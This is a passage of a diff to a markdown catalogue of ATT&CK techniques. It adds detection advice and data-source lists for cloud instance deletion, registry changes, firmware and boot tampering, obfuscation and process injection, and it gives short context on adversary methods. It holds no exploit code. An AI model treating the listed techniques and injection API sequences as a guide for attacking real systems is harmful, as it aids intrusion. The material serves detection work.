+>> The deletion of a new instance or virtual machine is a common part of operations within many cloud environments. Events should then not be viewed in isolation, but as part of a chain of behavior that could lead to other activities. For example, detecting a sequence of events such as the creation of an instance, mounting of a snapshot to that instance, and deletion of that instance by a new user account may indicate suspicious activity.
+>> 
+>> In AWS, CloudTrail logs capture the deletion of an instance in the <code>TerminateInstances</code> event, and in Azure the deletion of a VM may be captured in Azure activity logs.(Citation: AWS CloudTrail Search)(Citation: Azure Activity Logs) Google's Admin Activity audit logs within their Cloud Audit logs can be used to detect the usage of <code>gcloud compute instances delete</code> to delete a VM.(Citation: Cloud Audit Logs)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Instance: Instance Deletion
+>>-  Instance: Instance Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2600,6 +4306,17 @@ Permissions gained from the modification of infrastructure components may bypass
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Cloud Service: Cloud Service Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2621,6 +4338,20 @@ Permissions gained from the modification of infrastructure components may bypass
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Establish centralized logging of instance activity, which can be used to monitor and review system events even after reverting to a snapshot, rolling back changes, or changing persistence/type of storage. Monitor specifically for events related to snapshots and rollbacks and VM configuration changes, that are occurring outside of normal activity. To reduce false positives, valid change management procedures could introduce a known identifier that is logged with the change (e.g., tag or header) if supported by the cloud provider, to help distinguish valid, expected actions from malicious ones.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Instance: Instance Metadata
+>>-  Instance: Instance Modification
+>>-  Instance: Instance Start
+>>-  Instance: Instance Stop
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2646,6 +4377,17 @@ Adversaries may add, delete, or otherwise modify resource groups within an IaaS 
 
 In AWS environments, adversaries with appropriate permissions in a given account may call the `LeaveOrganization` API, causing the account to be severed from the AWS Organization to which it was tied and removing any Service Control Policies, guardrails, or restrictions imposed upon it by its former Organization. Alternatively, adversaries may call the `CreateAccount` API in order to create a new account within an AWS Organization. This account will use the same payment methods registered to the payment account but may not be subject to existing detections or Service Control Policies.(Citation: AWS RE:Inforce Threat Detection 2024)
 
+</details>
+
+<details><summary>Detection</summary>
+
+None
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Cloud Service: Cloud Service Modification
 </details>
 
 <details><summary>SPL</summary>
@@ -2675,6 +4417,27 @@ Finally, Registry modifications may also include actions to hide keys, such as p
 
 </details>
 
+<details><summary>Detection</summary>
+
+Modifications to the Registry are normal and occur throughout typical use of the Windows operating system. Consider enabling Registry Auditing on specific keys to produce an alertable event (Event ID 4657) whenever a value is changed (though this may not trigger when values are created with Reghide or other evasive methods). (Citation: Microsoft 4657 APR 2017) Changes to Registry entries that load software on Windows startup that do not correlate with known software, patch cycles, etc., are suspicious, as are additions or changes to files within the startup folder. Changes could also include new services and modification of existing binary paths to point to malicious files. If a change to a service-related entry occurs, then it will likely be followed by a local or remote service start or restart to execute the file.
+
+Monitor processes and command-line arguments for actions that could be taken to change or delete information in the Registry. Remote access tools with built-in features may interact directly with the Windows API to gather information. The Registry may also be modified through Windows system management tools such as [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047) and [PowerShell](https://attack.mitre.org/techniques/T1059/001), which may require additional logging features to be configured in the operating system to collect necessary information for analysis.
+
+Monitor for processes, command-line arguments, and API calls associated with concealing Registry keys, such as Reghide. (Citation: Microsoft Reghide NOV 2006) Inspect and cleanup malicious hidden Registry entries using Native Windows API calls and/or tools such as Autoruns (Citation: SpectorOps Hiding Reg Jul 2017) and RegDelNull (Citation: Microsoft RegDelNull July 2016).
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Network Traffic: Network Traffic Flow
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Windows Registry: Windows Registry Key Creation
+-  Windows Registry: Windows Registry Key Deletion
+-  Windows Registry: Windows Registry Key Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -2694,6 +4457,21 @@ Adversaries may make changes to the operating system of embedded network devices
 
 To change the operating system, the adversary typically only needs to affect this one file, replacing or modifying it.  This can either be done live in memory during system runtime for immediate effect, or in storage to implement the change on the next boot of the network device.
 
+</details>
+
+<details><summary>Detection</summary>
+
+Most embedded network devices provide a command to print the version of the currently running operating system.  Use this command to query the operating system for its version number and compare it to what is expected for the device in question.  Because this method may be used in conjunction with [Patch System Image](https://attack.mitre.org/techniques/T1601/001), it may be appropriate to also verify the integrity of the vendor provided operating system image file. 
+
+Compare the checksum of the operating system file with the checksum of a known good copy from a trusted source.  Some embedded network device platforms may have the capability to calculate the checksum of the file, while others may not.  Even for those platforms that have the capability, it is recommended to download a copy of the file to a trusted computer to calculate the checksum with software that is not compromised.  (Citation: Cisco IOS Software Integrity Assurance - Image File Verification)
+
+Many vendors of embedded network devices can provide advanced debugging support that will allow them to work with device owners to validate the integrity of the operating system running in memory.  If a compromise of the operating system is suspected, contact the vendor technical support and seek such services for a more thorough inspection of the current running system.  (Citation: Cisco IOS Software Integrity Assurance - Run-Time Memory Verification)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- File: File Modification
 </details>
 
 <details><summary>SPL</summary>
@@ -2717,6 +4495,17 @@ To change the operating system, the adversary typically only needs to affect thi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Many embedded network devices provide a command to print the version of the currently running operating system.  Use this command to query the operating system for its version number and compare it to what is expected for the device in question.  Because image downgrade may be used in conjunction with [Patch System Image](https://attack.mitre.org/techniques/T1601/001), it may be appropriate to also verify the integrity of the vendor provided operating system image file. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2750,6 +4539,19 @@ To change the operating system, the adversary typically only needs to affect thi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Compare the checksum of the operating system file with the checksum of a known good copy from a trusted source.  Some embedded network device platforms may have the capability to calculate the checksum of the file, while others may not.  Even for those platforms that have the capability, it is recommended to download a copy of the file to a trusted computer to calculate the checksum with software that is not compromised.(Citation: Cisco IOS Software Integrity Assurance - Image File Verification)
+>> 
+>> Many vendors of embedded network devices can provide advanced debugging support that will allow them to work with device owners to validate the integrity of the operating system running in memory.  If a compromise of the operating system is suspected, contact the vendor technical support and seek such services for a more thorough inspection of the current running system.  (Citation: Cisco IOS Software Integrity Assurance - Run-Time Memory Verification)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2775,6 +4577,20 @@ When an adversary takes control of such a boundary device, they can bypass its p
 
 </details>
 
+<details><summary>Detection</summary>
+
+Consider monitoring network traffic on both interfaces of border network devices with out-of-band packet capture or network flow data, using a different device than the one in question.  Look for traffic that should be prohibited by the intended network traffic policy enforcement for the border network device.
+
+Monitor the border network device’s configuration to validate that the policy enforcement sections are what was intended.  Look for rules that are less restrictive, or that allow specific traffic types that were not previously authorized.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Network Traffic: Network Traffic Content
+-  Network Traffic: Network Traffic Flow
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -2798,6 +4614,20 @@ When an adversary takes control of such a boundary device, they can bypass its p
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Consider monitoring network traffic on both interfaces of border network devices.  Compare packets transmitted by the device between networks to look for signs of NAT being implemented.  Packets which have their IP addresses changed should still have the same size and contents in the data encapsulated beyond Layer 3.  In some cases, Port Address Translation (PAT) may also be used by an adversary.
+>> 
+>> Monitor the border network device’s configuration to determine if any unintended NAT rules have been added without authorization.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Network Traffic: Network Traffic Content
+>>-  Network Traffic: Network Traffic Flow
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2825,6 +4655,32 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 
 </details>
 
+<details><summary>Detection</summary>
+
+Detection of file obfuscation is difficult unless artifacts are left behind by the obfuscation process that are uniquely detectable with a signature. If detection of the obfuscation itself is not possible, it may be possible to detect the malicious activity that caused the obfuscated file (for example, the method that was used to write, read, or modify the file on the file system). 
+
+Flag and analyze commands containing indicators of obfuscation and known suspicious syntax such as uninterpreted escape characters like '''^''' and '''"'''. Windows' Sysmon and Event ID 4688 displays command-line arguments for processes. Deobfuscation tools can be used to detect these indicators in files/payloads. (Citation: GitHub Revoke-Obfuscation) (Citation: FireEye Revoke-Obfuscation July 2017) (Citation: GitHub Office-Crackros Aug 2016) 
+
+Obfuscation used in payloads for Initial Access can be detected at the network. Use network intrusion detection systems and email gateway filtering to identify compressed and encrypted attachments and scripts. Some email attachment detonation systems can open compressed and encrypted attachments. Payloads delivered over an encrypted connection from a website require encrypted network traffic inspection. 
+
+The first detection of a malicious tool may trigger an anti-virus or other security tool alert. Similar events may also occur at the boundary through network IDS, email scanning appliance, etc. The initial detection should be treated as an indication of a potentially more invasive intrusion. The alerting system should be thoroughly investigated beyond that initial alert for activity that was not detected. Adversaries may continue with an operation, assuming that individual events like an anti-virus detect will not be investigated or that an analyst will not be able to conclusively link that event to other activity occurring on the network. 
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Application Log: Application Log Content
+-  Command: Command Execution
+-  File: File Creation
+-  File: File Metadata
+-  Module: Module Load
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Script: Script Execution
+-  WMI: WMI Creation
+-  Windows Registry: Windows Registry Key Creation
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -2844,6 +4700,17 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Depending on the method used to pad files, a file-based signature may be capable of detecting padding using a scanning or on-access based tool.  When executed, the resulting process from padded files may also exhibit other behavior characteristics of being used to conduct an intrusion such as system and network information Discovery or Lateral Movement, which could be used as event indicators that point to the source file. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2869,6 +4736,19 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  Script: Script Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2890,6 +4770,20 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor the execution file paths and command-line arguments for common compilers, such as csc.exe and GCC/MinGW, and correlate with other suspicious behavior to reduce false positives from normal user and administrator behavior. The compilation of payloads may also generate file creation and/or file write events. Look for non-native binary formats and cross-platform compiler and execution frameworks like Mono and determine if they have a legitimate purpose on the system.(Citation: TrendMicro WindowsAppMac) Typically these should only be used in specific and limited cases, like for software development.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  File: File Metadata
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2915,6 +4809,18 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2940,6 +4846,19 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>>-  Module: Module Load
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2965,6 +4884,18 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2992,6 +4923,18 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3017,6 +4960,19 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: Process Creation
+>>-  WMI: WMI Creation
+>>-  Windows Registry: Windows Registry Key Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3040,6 +4996,19 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Detection of HTML Smuggling is difficult as HTML5 and JavaScript attributes are used by legitimate services and applications. HTML Smuggling can be performed in many ways via JavaScript, developing rules for the different variants, with a combination of different encoding and/or encryption schemes, may be very challenging.(Citation: Outlflank HTML Smuggling 2018) Detecting specific JavaScript and/or HTML5 attribute strings such as <code>Blob</code>, <code>msSaveOrOpenBlob</code>, and/or <code>download</code> may be a good indicator of HTML Smuggling. These strings may also be used by legitimate services therefore it is possible to raise false positives.
+>> 
+>> Consider monitoring files downloaded from the Internet, possibly by HTML Smuggling, for suspicious activities. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3061,6 +5030,17 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> The first detection of a malicious tool may trigger an anti-virus or other security tool alert. Similar events may also occur at the boundary through network IDS, email scanning appliance, etc. The initial detection should be treated as an indication of a potentially more invasive intrusion. The alerting system should be thoroughly investigated beyond that initial alert for activity that was not detected. Adversaries may continue with an operation, assuming that individual events like an anti-virus detect will not be investigated or that an analyst will not be able to conclusively link that event to other activity occurring on the network.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Application Log: Application Log Content
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3084,6 +5064,17 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3107,6 +5098,18 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3127,6 +5130,19 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Application Log: Application Log Content
+>>-  File: File Creation
+>>-  File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3155,6 +5171,17 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3176,6 +5203,17 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use file scanning to look for known software packers or artifacts of packing techniques. Packing is not a definitive indicator of malicious activity, because legitimate software may use packing techniques to reduce binary size or to protect proprietary code.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3199,6 +5237,17 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Detection of steganography is difficult unless artifacts are left behind by the obfuscation process that are detectable with a known signature. Look for strings or other signatures left in system artifacts related to decoding steganography.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3220,6 +5269,17 @@ Adversaries may also abuse [Command Obfuscation](https://attack.mitre.org/techni
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3245,6 +5305,23 @@ For example, adversaries can add a malicious application path to the `~/Library/
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor for common command-line editors used to modify plist files located in auto-run locations, such as <code>\~/LaunchAgents</code>, <code>~/Library/Application Support/com.apple.backgroundtaskmanagementagent/backgrounditems.btm</code>, and an application's <code>Info.plist</code>. 
+
+Monitor for plist file modification immediately followed by code execution from <code>\~/Library/Scripts</code> and <code>~/Library/Preferences</code>. Also, monitor for significant changes to any path pointers in a modified plist.
+
+Identify new services executed from plist modified in the previous user's session. 
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  File: File Modification
+-  Process: Process Creation
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -3264,6 +5341,26 @@ Adversaries may abuse Pre-OS Boot mechanisms as a way to establish persistence o
 
 Adversaries may overwrite data in boot drivers or firmware such as BIOS (Basic Input/Output System) and The Unified Extensible Firmware Interface (UEFI) to persist on systems at a layer below the operating system. This can be particularly difficult to detect as malware at this level will not be detected by host software-based defenses.
 
+</details>
+
+<details><summary>Detection</summary>
+
+Perform integrity checking on pre-OS boot mechanisms that can be manipulated for malicious purposes. Take snapshots of boot records and firmware and compare against known good images. Log changes to boot records, BIOS, and EFI, which can be performed by API calls, and compare against known good behavior and patching.
+
+Disk check, forensic utilities, and data from device drivers (i.e. processes and API calls) may reveal anomalies that warrant deeper investigation.(Citation: ITWorld Hard Disk Health Dec 2014)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Drive: Drive Modification
+-  Driver: Driver Metadata
+-  File: File Creation
+-  File: File Modification
+-  Firmware: Firmware Modification
+-  Network Traffic: Network Connection Creation
+-  Process: OS API Execution
 </details>
 
 <details><summary>SPL</summary>
@@ -3289,6 +5386,19 @@ Adversaries may overwrite data in boot drivers or firmware such as BIOS (Basic I
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Perform integrity checking on MBR and VBR. Take snapshots of MBR and VBR and compare against known good samples. Report changes to MBR and VBR as they occur for indicators of suspicious activity and further analysis.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Drive: Drive Modification
+>>-  File: File Creation
+>>-  File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3310,6 +5420,21 @@ Adversaries may overwrite data in boot drivers or firmware such as BIOS (Basic I
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Data and telemetry from use of device drivers (i.e. processes and API calls) and/or provided by SMART (Self-Monitoring, Analysis and Reporting Technology) disk monitoring may reveal malicious manipulations of components.(Citation: SanDisk SMART)(Citation: SmartMontools) Otherwise, this technique may be difficult to detect since malicious activity is taking place on system components possibly outside the purview of OS security and integrity mechanisms.
+>> 
+>> Disk check and forensic utilities may reveal indicators of malicious firmware such as strings, unexpected disk partition table entries, or blocks of otherwise unusual memory that warrant deeper investigation.(Citation: ITWorld Hard Disk Health Dec 2014) Also consider comparing components, including hashes of component firmware and behavior, against known good images.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Driver: Driver Metadata
+>>-  Firmware: Firmware Modification
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3332,6 +5457,17 @@ Adversaries may overwrite data in boot drivers or firmware such as BIOS (Basic I
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> There are no documented means for defenders to validate the operation of the ROMMON outside of vendor support. If a network device is suspected of being compromised, contact the vendor to assist in further investigation.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Firmware: Firmware Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3353,6 +5489,19 @@ Adversaries may overwrite data in boot drivers or firmware such as BIOS (Basic I
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> System firmware manipulation may be detected. (Citation: MITRE Trustworthy Firmware Measurement) Dump and inspect BIOS images on vulnerable systems and compare against known good images. (Citation: MITRE Copernicus) Analyze differences to determine if malicious changes have occurred. Log attempts to read/write to BIOS and compare against known patching behavior.
+>> 
+>> Likewise, EFI modules can be collected and compared against a known-clean list of EFI executable binaries to detect potentially malicious modules. The CHIPSEC framework can be used for analysis to determine if firmware modifications have been performed. (Citation: McAfee CHIPSEC Blog) (Citation: Github CHIPSEC) (Citation: Intel HackingTeam UEFI Rootkit)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Firmware: Firmware Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3374,6 +5523,21 @@ Adversaries may overwrite data in boot drivers or firmware such as BIOS (Basic I
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Consider comparing a copy of the network device configuration and system image against a known-good version to discover unauthorized changes to system boot, startup configuration, or the running OS. (Citation: Cisco IOS Software Integrity Assurance - Secure Boot) (Citation: Cisco IOS Software Integrity Assurance - Image File Verification)The same process can be accomplished through a comparison of the run-time memory, though this is non-trivial and may require assistance from the vendor.  (Citation: Cisco IOS Software Integrity Assurance - Run-Time Memory Verification)
+>> 
+>> Review command history in either the console or as part of the running memory to determine if unauthorized or suspicious commands were used to modify device configuration. (Citation: Cisco IOS Software Integrity Assurance - Command History) Check boot information including system uptime, image booted, and startup configuration to determine if results are consistent with expected behavior in the environment. (Citation: Cisco IOS Software Integrity Assurance - Boot Information) Monitor unusual connections or connection attempts to the device that may specifically target TFTP or other file-sharing protocols.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Firmware: Firmware Modification
+>>-  Network Traffic: Network Connection Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3399,6 +5563,31 @@ More sophisticated samples may perform multiple process injections to segment mo
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code>, <code>SuspendThread</code>/<code>SetThreadContext</code>/<code>ResumeThread</code>, <code>QueueUserAPC</code>/<code>NtQueueApcThread</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017) 
+
+Monitor DLL/PE file events, specifically creation of these binary files as well as the loading of DLLs into processes. Look for DLLs that are not recognized or not normally loaded into a process. 
+
+Monitoring for Linux specific calls such as the ptrace system call should not generate large amounts of data due to their specialized nature, and can be a very effective method to detect some of the common process injection methods.(Citation: ArtOfMemoryForensics)  (Citation: GNU Acct)  (Citation: RHEL auditd)  (Citation: Chokepoint preload rootkits) 
+
+Monitor for named pipe creation and connection events (Event IDs 17 and 18) for possible indicators of infected processes with external modules.(Citation: Microsoft Sysmon v6 May 2017) 
+
+Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- File: File Metadata
+-  File: File Modification
+-  Module: Module Load
+-  Process: OS API Execution
+-  Process: Process Access
+-  Process: Process Metadata
+-  Process: Process Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -3422,6 +5611,21 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>SuspendThread</code>/<code>SetThreadContext</code>/<code>ResumeThread</code>, <code>QueueUserAPC</code>/<code>NtQueueApcThread</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Access
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3449,6 +5653,25 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code> and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
+>> 
+>> Monitor DLL/PE file events, specifically creation of these binary files as well as the loading of DLLs into processes. Look for DLLs that are not recognized or not normally loaded into a process. 
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Module: Module Load
+>>-  Process: OS API Execution
+>>-  Process: Process Access
+>>-  Process: Process Metadata
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3476,6 +5699,17 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for API calls related to enumerating and manipulating EWM such as GetWindowLong (Citation: Microsoft GetWindowLong function) and SetWindowLong (Citation: Microsoft SetWindowLong function). Malware associated with this technique have also used SendNotifyMessage (Citation: Microsoft SendNotifyMessage function) to trigger the associated window procedure and eventual malicious injection. (Citation: Elastic Process Injection July 2017)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3503,6 +5737,22 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>FindWindow</code>, <code>FindWindowEx</code>, <code>EnumWindows</code>, <code>EnumChildWindows</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be abused for this technique. 
+>> 
+>> Consider monitoring for excessive use of <code>SendMessage</code> and/or <code>PostMessage</code> API functions with <code>LVM_SETITEMPOSITION</code> and/or <code>LVM_GETITEMPOSITION</code> arguments.
+>> 
+>> Analyze process behavior to determine if a process is performing unusual actions, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -3526,6 +5776,21 @@ More sophisticated samples may perform multiple process injections to segment mo
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
